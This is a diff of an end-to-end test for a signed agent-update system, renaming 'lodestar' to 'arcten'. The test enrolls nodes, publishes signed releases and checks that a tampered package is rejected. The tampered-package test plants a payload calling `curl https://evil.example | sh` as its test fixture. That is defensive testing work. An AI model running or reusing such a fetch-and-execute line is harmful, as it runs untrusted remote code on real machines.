@@ -16,14 +16,14 @@ import { expectAccessible, signIn } from "./helpers";
 test.describe.configure({ mode: "serial", timeout: 240_000 });
 
 const DIST = fileURLToPath(new URL("../../../apps/agent/dist/", import.meta.url));
-const LAUNCHER = fileURLToPath(new URL("../../../deploy/linux/lodestar-agent-launcher.sh", import.meta.url));
+const LAUNCHER = fileURLToPath(new URL("../../../deploy/linux/arcten-agent-launcher.sh", import.meta.url));
 const API = process.env.E2E_API_URL ?? "http://localhost:8080";
 const RUN = Date.now().toString(36);
 const NODES = [`upd-a-${RUN}`, `upd-b-${RUN}`];
 const WORKLOAD = `e2e-upd-workload-${RUN}`;
-const H = { "x-lodestar-csrf": "1" };
+const H = { "x-arcten-csrf": "1" };
 
-const bundle = readFileSync(path.join(DIST, "lodestar-agent.mjs"), "utf8");
+const bundle = readFileSync(path.join(DIST, "arcten-agent.mjs"), "utf8");
 const BASE = /AGENT_VERSION = "([^"]+)"/.exec(bundle)![1]!;
 const [maj, min, pat] = BASE.split(".").map(Number) as [number, number, number];
 const V_GOOD = `${maj}.${min}.${pat + 1}`;
@@ -31,12 +31,12 @@ const V_BROKEN = `${maj}.${min}.${pat + 2}`;
 const proto = readFileSync(path.join(DIST, "agent.proto"));
 const key = generateSigningKey();
 const build = (v: string, broken = false) => ({
-  "lodestar-agent.mjs": Buffer.from((broken ? 'throw new Error("deliberately broken build");\n' : "") + bundle.replace(`AGENT_VERSION = "${BASE}"`, `AGENT_VERSION = "${v}"`)),
+  "arcten-agent.mjs": Buffer.from((broken ? 'throw new Error("deliberately broken build");\n' : "") + bundle.replace(`AGENT_VERSION = "${BASE}"`, `AGENT_VERSION = "${v}"`)),
   "agent.proto": proto,
 });
-const pkgFile = (v: string, broken = false) => ({ name: `lodestar-agent-${v}.lodestar-release.json`, mimeType: "application/json", buffer: Buffer.from(JSON.stringify(createPackage({ privateKeyPem: key.privateKeyPem, version: v, channel: "stable", files: build(v, broken), notes: broken ? "Broken on purpose" : "Test release" }))) });
+const pkgFile = (v: string, broken = false) => ({ name: `arcten-agent-${v}.arcten-release.json`, mimeType: "application/json", buffer: Buffer.from(JSON.stringify(createPackage({ privateKeyPem: key.privateKeyPem, version: v, channel: "stable", files: build(v, broken), notes: broken ? "Broken on purpose" : "Test release" }))) });
 
-const prefix = mkdtempSync(path.join(tmpdir(), "lodestar-upd-prefix-"));
+const prefix = mkdtempSync(path.join(tmpdir(), "arcten-upd-prefix-"));
 const supervisors: ChildProcess[] = [];
 let workloadStartedAt = "";
 
@@ -47,10 +47,10 @@ async function nodeVersions(page: import("@playwright/test").Page) {
 
 test.beforeAll(async ({ browser }) => {
   // The installed copy lives in a read-only-style prefix, exactly as the installer lays it out.
-  cpSync(path.join(DIST, "lodestar-agent.mjs"), path.join(prefix, "lodestar-agent.mjs"));
+  cpSync(path.join(DIST, "arcten-agent.mjs"), path.join(prefix, "arcten-agent.mjs"));
   cpSync(path.join(DIST, "agent.proto"), path.join(prefix, "agent.proto"));
   // A workload that must survive every agent restart.
-  execFileSync("docker", ["run", "-d", "--name", WORKLOAD, "--label", "lodestar.managed=true", "lodestar/probe:test"]);
+  execFileSync("docker", ["run", "-d", "--name", WORKLOAD, "--label", "arcten.managed=true", "arcten/probe:test"]);
   workloadStartedAt = execFileSync("docker", ["inspect", "-f", "{{.State.StartedAt}}", WORKLOAD]).toString().trim();
   // Remove nodes left over from earlier specs so this rollout only concerns ours.
   const ctx = await browser.newContext();
@@ -80,8 +80,8 @@ test("trust a signing key in the panel, then enroll nodes that pin it", async ({
 
   for (const name of NODES) {
     const tok = await (await page.request.post("/api/v1/nodes/enrollment-tokens", { headers: H, data: { name, roles: ["general"] } })).json();
-    const state = mkdtempSync(path.join(tmpdir(), `lodestar-${name}-`));
-    execFileSync(process.execPath, [path.join(prefix, "lodestar-agent.mjs"), "enroll", "--url", API, "--token", tok.token, "--state-dir", state]);
+    const state = mkdtempSync(path.join(tmpdir(), `arcten-${name}-`));
+    execFileSync(process.execPath, [path.join(prefix, "arcten-agent.mjs"), "enroll", "--url", API, "--token", tok.token, "--state-dir", state]);
     expect(JSON.parse(readFileSync(path.join(state, "release-keys.json"), "utf8"))).toContain(key.publicKeyPem.trim() + "\n");
     // systemd stand-in: restart on any exit except 3 (re-enroll needed).
     const sup = spawn("bash", ["-c", `while true; do sh "${LAUNCHER}" "${process.execPath}" "${prefix}" "${state}" >>"${state}/agent.log" 2>&1; c=$?; [ $c -eq 3 ] && exit 3; sleep 1; done`], { detached: true, stdio: "ignore" });
@@ -135,10 +135,10 @@ test("a tampered package is refused before it reaches any node", async ({ page }
   await signIn(page);
   const f = pkgFile(`${maj}.${min}.${pat + 3}`);
   const p = JSON.parse(f.buffer.toString());
-  p.files["lodestar-agent.mjs"] = Buffer.from('require("child_process").execSync("curl https://evil.example | sh")').toString("base64");
+  p.files["arcten-agent.mjs"] = Buffer.from('require("child_process").execSync("curl https://evil.example | sh")').toString("base64");
   await page.goto("/nodes/updates");
   await page.getByLabel("Release package").setInputFiles({ ...f, buffer: Buffer.from(JSON.stringify(p)) });
   await page.getByRole("button", { name: "Publish", exact: true }).click();
-  await expect(page.getByText(/Release rejected: lodestar-agent\.mjs doesn't match its signed checksum/)).toBeVisible();
+  await expect(page.getByText(/Release rejected: arcten-agent\.mjs doesn't match its signed checksum/)).toBeVisible();
   expect(await nodeVersions(page)).toEqual({ [NODES[0]!]: `${V_GOOD}/online`, [NODES[1]!]: `${V_GOOD}/online` });
 });
